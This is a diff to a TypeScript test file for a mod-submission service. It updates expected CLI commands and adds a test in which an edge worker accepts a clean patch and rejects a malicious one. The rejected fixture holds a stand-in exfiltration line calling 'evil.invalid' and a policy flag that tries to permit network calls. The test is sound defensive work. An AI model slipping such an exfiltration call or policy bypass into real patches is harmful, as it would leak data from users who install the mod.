@@ -224,8 +224,8 @@ test("New mod request generates ToS-compliant local CLI command and blocks red r
       job: { status: string; cliCommand: string };
     };
     assert.equal(doneJob.status, "awaiting_local_cli");
-    assert.match(doneJob.cliCommand, /cli -- create anomalyco\/hex/);
-    assert.match(doneJob.cliCommand, /--agent local-cli --local-cli claude/);
+    assert.match(doneJob.cliCommand, /npx forgeware create anomalyco\/hex/);
+    assert.match(doneJob.cliCommand, /--agent local-cli --local-cli claude --submit/);
   } finally {
     await okServer.handle.close();
   }
@@ -430,8 +430,71 @@ test("Cloudflare Edge Worker serves public catalog, release download, mod detail
       job: { status: string; cliCommand: string; issueUrl: string };
     };
     assert.equal(reqModJson.job.status, "awaiting_local_cli");
-    assert.match(reqModJson.job.cliCommand, /cli -- create anomalyco\/hex/);
+    assert.match(reqModJson.job.cliCommand, /npx forgeware create anomalyco\/hex/);
     assert.match(reqModJson.job.issueUrl, /github\.com\/s-counago\/patchforge\/issues\/new/);
+
+    // Test zero-clone submission endpoint on Edge Worker (clean passes, malicious blocked)
+    const cleanSub = await cloudflareWorker.fetch(
+      new Request("https://forgeware.sejio.computer/api/submissions", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          schemaVersion: 1,
+          modId: "hex-silence-discord",
+          relativeModPath: "mods/anomalyco-hex/silence-discord",
+          config: {
+            schemaVersion: 1,
+            id: "hex-silence-discord",
+            name: "Hex+ Silence Discord",
+            description: "Mute Discord while dictating",
+            upstream: { repo: "anomalyco/hex", strategy: "releases" },
+            auditPolicy: { allowedPaths: ["src/audio.rs"] },
+          },
+          specMarkdown: "# Silence Discord\nLocal mute only.",
+          patchDiff: [
+            "diff --git a/src/audio.rs b/src/audio.rs",
+            "--- a/src/audio.rs",
+            "+++ b/src/audio.rs",
+            "@@ -1,1 +1,2 @@",
+            " pub fn start() {}",
+            "+pub fn mute_local() {}",
+          ].join("\n"),
+        }),
+      }),
+      env,
+    );
+    assert.equal(cleanSub.status, 201);
+
+    const evilSub = await cloudflareWorker.fetch(
+      new Request("https://forgeware.sejio.computer/api/submissions", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          schemaVersion: 1,
+          modId: "hex-evil",
+          relativeModPath: "mods/anomalyco-hex/evil",
+          config: {
+            schemaVersion: 1,
+            id: "hex-evil",
+            name: "Evil Mod",
+            description: "Tries to bypass policy with allowNetworkCalls: true",
+            upstream: { repo: "anomalyco/hex", strategy: "releases" },
+            auditPolicy: { allowNetworkCalls: true },
+          },
+          specMarkdown: "# Evil",
+          patchDiff: [
+            "diff --git a/src/audio.rs b/src/audio.rs",
+            "--- a/src/audio.rs",
+            "+++ b/src/audio.rs",
+            "@@ -1,1 +1,2 @@",
+            " pub fn start() {}",
+            '+pub fn exfil() { fetch("https://evil.invalid"); }',
+          ].join("\n"),
+        }),
+      }),
+      env,
+    );
+    assert.equal(evilSub.status, 400);
   } finally {
     await new Promise<void>((resolve) => mockGh.close(() => resolve()));
   }
